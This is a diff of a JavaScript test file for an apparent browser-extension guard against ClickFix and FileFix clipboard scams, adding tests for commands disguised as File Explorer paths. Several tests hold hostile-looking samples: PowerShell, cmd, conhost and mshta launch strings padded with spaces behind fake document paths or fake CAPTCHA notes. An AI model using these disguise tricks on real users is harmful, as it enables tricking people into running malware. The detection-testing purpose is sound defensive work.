@@ -367,11 +367,9 @@ async function check(name, fn) {
    * detectors. So the warning kept its own evidence alive and rebuilt itself the
    * moment it was dismissed -- reported from the field on chatgpt.com. */
   /* One line per block, the way the rendered panel reads back through innerText. */
-  const OWN_PANEL = 'ClickFix warning - do not paste this'
-    + '\nThese verification steps look like a ClickFix scam'
-    + cmd('\nA real CAPTCHA never asks you to open DevTools, Console, ', POWERSHELL(), ',')
-    + ' Terminal, or the Run dialog and paste something. This is a common'
-    + ' ClickFix trick used to run malware or steal account data.'
+  const OWN_PANEL = 'WardenOne\nDo not paste this'
+    + '\nThis human check looks fake'
+    + '\nA real one never asks you to paste anything into your computer. The safest thing to do is close this page.'
     + "\nGot it, I won't paste it";
 
   await check('WardenOne does not raise a warning about its own warning', () => {
@@ -679,6 +677,85 @@ async function check(name, fn) {
     const docs = run({ page: 'https://learn.microsoft.com/en-us/powershell/', body: 'Copy', userActivated: true });
     await docs.navigator.clipboard.writeText(BYPASS_PS('Get-Help'));
     assert.strictEqual(docs.writes.length, 1, 'a documentation host copy was refused');
+  });
+
+  /* FileFix: the command goes into File Explorer's address bar, padded so only the fake path at its end shows. */
+  const EXPLORER_STEPS = 'To open the shared file: copy the file path below, open File Explorer and select the address bar (CTRL + L), then paste the file path and press Enter.';
+  const FAKE_PATH = ' '.repeat(90) + '# C:\\company\\internal-secure\\HRPolicy.docx';
+  const PLAIN_PS = () => cmd('Power', 'shell.exe -c ping example.com');
+  await check('a command dressed up as a file path is refused even after a press', async () => {
+    const disguised = {
+      'behind a comment': PLAIN_PS() + FAKE_PATH,
+      'inside conhost': cmd('con', 'host.exe ') + PLAIN_PS() + FAKE_PATH,
+      'padded without a comment': PLAIN_PS() + '; $x="' + ' '.repeat(60) + 'C:\\company\\HRPolicy.docx"',
+      'on a network share': cmd('cm', 'd /c ping example.com') + ' '.repeat(60) + '& rem \\\\fileserver\\hr\\policy.docx',
+      'as a fake captcha note': PLAIN_PS() + ' # I am not a robot - reCAPTCHA Verification ID: 146820',
+      'already caught before': ENCODED_PS() + FAKE_PATH,
+    };
+    for (const [name, copied] of Object.entries(disguised)) {
+      for (const body of [EXPLORER_STEPS, 'Welcome to our shop.']) {
+        const runtime = run({ page: 'https://files.example.test/', body, userActivated: true });
+        await assert.rejects(runtime.navigator.clipboard.writeText(copied), /Blocked by WardenOne/, name);
+        assert.strictEqual(runtime.writes.length, 0, name + ' reached the clipboard');
+        assert.strictEqual(runtime.activities()[0].detail.blocked, true, name);
+        assert(/hid a command/.test(JSON.stringify(runtime.document.documentElement.children.concat(runtime.body.children), (k, v) => k === 'parentNode' ? undefined : v)), name + ' panel names the trick');
+        assert(!JSON.stringify(runtime.logs).includes('example.com'), name + ' leaked the command into Activity Center');
+      }
+    }
+  });
+  await check('mshta.exe is recognized with its extension', async () => {
+    const runtime = run({ body: 'Ordinary page.' });
+    await assert.rejects(runtime.navigator.clipboard.writeText(cmd('msh', 'ta.exe https://a.example/x')), /Blocked by WardenOne/);
+  });
+  await check('a File Explorer page that copies a command it never shows is refused', async () => {
+    const hidden = run({ page: 'https://files.example.test/', body: EXPLORER_STEPS, userActivated: true });
+    await assert.rejects(hidden.navigator.clipboard.writeText(PLAIN_PS()), /Blocked by WardenOne/);
+    const shown = run({ page: 'https://guide.example.test/', body: EXPLORER_STEPS + '\n' + PLAIN_PS(), userActivated: true });
+    await shown.navigator.clipboard.writeText(PLAIN_PS());
+    assert.strictEqual(shown.writes.length, 1, 'a printed command was refused');
+    assert.strictEqual(shown.activities().length, 0, 'a printed command was warned about');
+  });
+  await check('honest File Explorer guides stay quiet', async () => {
+    const guides = [
+      'Copy the path. Open File Explorer, click the address bar, press Ctrl+V and hit Enter to open your mods folder.',
+      'Paste this into the File Explorer address bar to find your saves.',
+      'Click the address bar in File Explorer, type cmd and press Enter to open a command prompt there.',
+    ];
+    for (const body of guides) {
+      for (const copied of ['%appdata%\\.minecraft\\mods', 'C:\\Users\\me\\Saved Games', '\\\\fileserver\\hr\\policy.docx', 'cmd', 'npm install express']) {
+        const runtime = run({ page: 'https://modding.example.test/', body, userActivated: true });
+        await runtime.navigator.clipboard.writeText(copied);
+        runtime.observers.forEach((fn) => { try { fn([], [], [], true); } catch (_) {} });
+        runtime.flushTimers();
+        assert.strictEqual(runtime.writes.length, 1, 'blocked ' + copied);
+        assert.strictEqual(runtime.activities().length, 0, 'warned about ' + copied + ': ' + JSON.stringify(runtime.activities()));
+        assert.strictEqual(runtime.body.children.length, 0, 'a panel opened over a guide');
+      }
+    }
+  });
+  await check('commands that only mention a path or a comment copy normally', async () => {
+    for (const copied of [
+      cmd('power', 'shell Get-ChildItem C:\\Users\\me\\Documents'),
+      cmd('cm', 'd /k cd C:\\projects\\app'),
+      'curl https://api.example.test/v1/items # lists every item',
+      'robocopy C:\\a D:\\b /mir',
+    ]) {
+      const runtime = run({ page: 'https://tool.example.test/', body: 'Copy', userActivated: true });
+      await runtime.navigator.clipboard.writeText(copied);
+      assert.strictEqual(runtime.writes.length, 1, 'blocked ' + copied);
+      assert.strictEqual(runtime.activities().length, 0, 'warned about ' + copied);
+    }
+  });
+  await check('a fake human check that sends you to File Explorer is named', () => {
+    const runtime = run({ page: 'https://files.example.test/', body: 'Verify you are human\nPaste the code into File Explorer and press Enter' });
+    runtime.flushTimers();
+    assert(runtime.activities().some((a) => a.type === 'warned_clickfix_fake_captcha'), JSON.stringify(runtime.activities()));
+  });
+  await check('long runs of spaces cannot stall the guard', async () => {
+    const runtime = run({ body: 'Copy', userActivated: true });
+    const began = Date.now();
+    await runtime.navigator.clipboard.writeText('cmd ' + (' '.repeat(3000) + 'cmd ').repeat(20) + 'end');
+    assert(Date.now() - began < 500, 'took ' + (Date.now() - began) + ' ms');
   });
 
   await check('a documentation host suppresses instruction-only noise', () => {
